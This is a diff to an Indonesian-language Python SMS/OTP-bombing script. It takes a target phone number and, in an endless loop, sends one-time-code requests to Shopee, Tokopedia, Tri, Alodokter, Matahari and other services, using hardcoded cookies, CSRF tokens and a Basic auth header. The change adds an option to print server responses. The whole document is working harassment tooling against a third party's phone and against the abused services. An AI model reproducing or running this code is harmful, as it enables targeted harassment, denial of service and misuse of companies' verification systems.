@@ -29,14 +29,28 @@ def countdown(time_sec):
         time_sec -= 1
     print(" " * 60, end='\r')
 
-# FUNGSI PEMBANTU: Menampilkan log berhasil, gagal, atau mati
-def req(method, name, url, **kwargs):
+# FUNGSI PEMBANTU: Menampilkan log + isi pesan asli dari server
+def req(method, name, url, show_log=False, **kwargs):
     try:
         res = requests.request(method, url, timeout=5, **kwargs)
+        
+        # Bersihkan teks dari enter dan spasi berlebih
+        resp_text = res.text.replace("\n", " ").replace("\r", " ").strip()
+        
+        # Potong teks jika terlalu panjang agar tidak memenuhi terminal
+        snippet = (resp_text[:120] + "...") if len(resp_text) > 120 else resp_text
+        
         if res.status_code in (200, 201, 202):
-            print(f"{hijau}[OK] {name}{putih} - Request diterima")
+            if show_log:
+                print(f"{hijau}[OK] {name}{putih} - {snippet}")
+            else:
+                print(f"{hijau}[OK] {name}{putih} - Request diterima")
         else:
-            print(f"{kuning}[GAGAL] {name}{putih} - Ditolak server (HTTP {res.status_code})")
+            if show_log:
+                print(f"{kuning}[GAGAL] {name}{putih} - HTTP {res.status_code}: {snippet}")
+            else:
+                print(f"{kuning}[GAGAL] {name}{putih} - Ditolak server (HTTP {res.status_code})")
+                
     except requests.exceptions.Timeout:
         print(f"{merah}[TIMEOUT] {name}{putih} - Server terlalu lama merespons")
     except requests.exceptions.ConnectionError:
@@ -44,7 +58,7 @@ def req(method, name, url, **kwargs):
     except Exception as e:
         print(f"{merah}[ERROR] {name}{putih} - {type(e).__name__}")
 
-def jam(nomor): 
+def jam(nomor, show_log): 
     print("Program Berjalan!")
     b = nomor[1:12]
     c = "62" + b
@@ -55,33 +69,33 @@ def jam(nomor):
         # ==========================================
         # --- API YANG MASIH BERFUNGSI (OK) ---
         # ==========================================
-        req("POST", "Thai_friendly", "https://www.thaifriendly.com/pl/index.php", headers={'user-agent':'Mozilla/5.0'}, data={'z':'phonelogingetpin','country':'62','number':b,'ppclienttoken':'igq39qdc9rwk2ax1zrgdq'})
+        req("POST", "Thai_friendly", "https://www.thaifriendly.com/pl/index.php", show_log=show_log, headers={'user-agent':'Mozilla/5.0'}, data={'z':'phonelogingetpin','country':'62','number':b,'ppclienttoken':'igq39qdc9rwk2ax1zrgdq'})
         
         shopee_cookies = "REC_T_ID=e7bfd49e-b230-11ec-bdcc-2cea7f46f39f; csrftoken=I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd;"
-        req("POST", "Shopee", "https://shopee.co.id/api/v4/otp/send_vcode", data={"phone":c,"force_channel":"true","operation":7,"channel":2,"supported_channels":[1,2,3]}, headers={"User-Agent": "Mozilla/5.0", "x-csrftoken": "I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd", "cookie": shopee_cookies})
+        req("POST", "Shopee", "https://shopee.co.id/api/v4/otp/send_vcode", show_log=show_log, data={"phone":c,"force_channel":"true","operation":7,"channel":2,"supported_channels":[1,2,3]}, headers={"User-Agent": "Mozilla/5.0", "x-csrftoken": "I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd", "cookie": shopee_cookies})
         
-        req("POST", "RupiahCepat", "https://apiservice.rupiahcepatweb.com/webapi/v1/request_login_register_auth_code", headers={"accept": "application/json", "content-type": "application/x-www-form-urlencoded; charset=UTF-8"}, data={"data":json.dumps({"mobile":nomor,"noise":"1583590641573155574","request_time":"158359064157312","access_token":"11111"})})
+        req("POST", "RupiahCepat", "https://apiservice.rupiahcepatweb.com/webapi/v1/request_login_register_auth_code", show_log=show_log, headers={"accept": "application/json", "content-type": "application/x-www-form-urlencoded; charset=UTF-8"}, data={"data":json.dumps({"mobile":nomor,"noise":"1583590641573155574","request_time":"158359064157312","access_token":"11111"})})
         
-        req("POST", "Klikwa", "https://api.klikwa.net/v1/number/sendotp", headers={'Authorization':'Basic QjMzOkZSMzM='}, data=json.dumps({"number":"+62"+b}))
+        req("POST", "Klikwa", "https://api.klikwa.net/v1/number/sendotp", show_log=show_log, headers={'Authorization':'Basic QjMzOkZSMzM='}, data=json.dumps({"number":"+62"+b}))
         
-        req("POST", "Tri", "https://registrasi.tri.co.id/daftar/generateOTP?", data={'msisdn':nomor})
+        req("POST", "Tri", "https://registrasi.tri.co.id/daftar/generateOTP?", show_log=show_log, data={'msisdn':nomor})
         
-        req("POST", "Matahari", "https://www.matahari.com/rest/V1/thorCustomers/registration-resend-otp", data=json.dumps({"otp_request":{"mobile_number":nomor,"mobile_country_code":"+62"}}))
+        req("POST", "Matahari", "https://www.matahari.com/rest/V1/thorCustomers/registration-resend-otp", show_log=show_log, data=json.dumps({"otp_request":{"mobile_number":nomor,"mobile_country_code":"+62"}}))
         
-        req("POST", "Omamori", "https://omamoriexpress.isellershop.com/services/identity/requestOTP", data={'destination':'0'+b,'otpLength':'6'})
+        req("POST", "Omamori", "https://omamoriexpress.isellershop.com/services/identity/requestOTP", show_log=show_log, data={'destination':'0'+b,'otpLength':'6'})
         
-        req("GET", "Pinjamindo", f"https://appapi.pinjamindo.co.id/api/v1/custom/send_verify_code?mobile=62{b}&af_id=1603255661130-6766273395770306663&app=pinjamindo&b=vivo&c=GooglePlay&gaid=bce68810-4f8a-4675-9452-e0d8565c9a50&instance_id=eEARw8yXQImtIANt3oU0zh&is_root=0&l=in&m=vivo+1902&os=android&r=9&sdk=28&simulator=0&t=1432349188&v=10011&sign=46565D573B5BB08099A60A3414F265550092E215")
+        req("GET", "Pinjamindo", f"https://appapi.pinjamindo.co.id/api/v1/custom/send_verify_code?mobile=62{b}&af_id=1603255661130-6766273395770306663&app=pinjamindo&b=vivo&c=GooglePlay&gaid=bce68810-4f8a-4675-9452-e0d8565c9a50&instance_id=eEARw8yXQImtIANt3oU0zh&is_root=0&l=in&m=vivo+1902&os=android&r=9&sdk=28&simulator=0&t=1432349188&v=10011&sign=46565D573B5BB08099A60A3414F265550092E215", show_log=show_log)
         
-        req("POST", "Harnic", "https://harnic.id:443/login/phone_auth_OTP", data={'phone':nomor})
+        req("POST", "Harnic", "https://harnic.id:443/login/phone_auth_OTP", show_log=show_log, data={'phone':nomor})
         
-        req("POST", "Alodokter", "https://www.alodokter.com/login-with-phone-number", data=json.dumps({"user": {"phone": "0"+nomor}}))
+        req("POST", "Alodokter", "https://www.alodokter.com/login-with-phone-number", show_log=show_log, data=json.dumps({"user": {"phone": "0"+nomor}}))
         
-        # (Opsional) Tokopedia agak rawan gagal karena butuh token, saya taruh di sini
+        # (Opsional) Tokopedia agak rawan gagal karena butuh token
         try:
             r = requests.get(f'https://accounts.tokopedia.com/otp/c/page?otp_type=116&msisdn={nomor}', headers={'User-Agent': "Mozilla/5.0"}, timeout=5)
             tk = re.search(r'\<input\ id=\"Token\"\ value=\"(.*?)\"\ type\=\"hidden\"\>', r.text)
             if tk:
-                req("POST", "Tokopedia", 'https://accounts.tokopedia.com/otp/c/ajax/request-wa', headers={'User-Agent': "Mozilla/5.0",'Content-Type' : 'application/x-www-form-urlencoded; charset=UTF-8'}, data={"otp_type" : "116","msisdn" : nomor,"tk" : tk.group(1),"email" : '',"original_param" : "","user_id" : "","signature" : "","number_otp_digit" : "6"})
+                req("POST", "Tokopedia", 'https://accounts.tokopedia.com/otp/c/ajax/request-wa', show_log=show_log, headers={'User-Agent': "Mozilla/5.0",'Content-Type' : 'application/x-www-form-urlencoded; charset=UTF-8'}, data={"otp_type" : "116","msisdn" : nomor,"tk" : tk.group(1),"email" : '',"original_param" : "","user_id" : "","signature" : "","number_otp_digit" : "6"})
         except Exception: pass
 
 
@@ -145,8 +159,20 @@ def main():
     if nomor.startswith("0"):
         nomor = nomor[1:] 
     
+    # Pilihan menampilkan log
+    while True:
+        log_choice = input(f"{putih}Tampilkan log detail respons dari server? (y/t): {hijau}").lower()
+        if log_choice == 'y':
+            show_log = True
+            break
+        elif log_choice == 't':
+            show_log = False
+            break
+        else:
+            print("Pilihan tidak valid. Masukkan 'y' atau 't'.")
+
     print(f"{putih}Infinite Loop Spam ke {merah}{nomor} {putih}is Ready!")
-    jam(nomor)
+    jam(nomor, show_log)
 
 if __name__ == "__main__":
     try:
